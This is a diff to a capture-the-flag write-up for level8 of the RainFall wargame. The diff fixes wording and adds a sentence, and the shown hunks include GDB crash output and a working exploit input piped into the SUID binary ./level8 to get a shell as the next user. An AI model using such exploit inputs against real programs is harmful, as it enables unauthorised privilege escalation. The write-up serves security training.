@@ -33,7 +33,7 @@ login
 Program received signal SIGSEGV, Segmentation fault.
 0x080486e7 in main ()
 ```
-Examine what happens nat failed instruction. It moves value offsetted `0x8049aac+0x20` into `eax` register.
+Examine what happened at failed instruction. It moves value has offset `0x8049aac+0x20` into `eax` register.
 ```gdb
 (gdb) disassemble $eip
 [...]
@@ -180,8 +180,10 @@ Continuing.
 $ id
 uid=2008(level8) gid=2008(level8) groups=2008(level8),100(users)
 ```
-
 As GDB drops SUID, run same input outside GDB.
+
+
+Exploit and log on to the next level.
 ```shell
 level8@RainFall:~$ (echo -e "auth root\n"; echo "service AAAAAAAAAAAAAAAAAAAA\n"; echo -n "login"; cat -) | ./level8
 (nil), (nil)
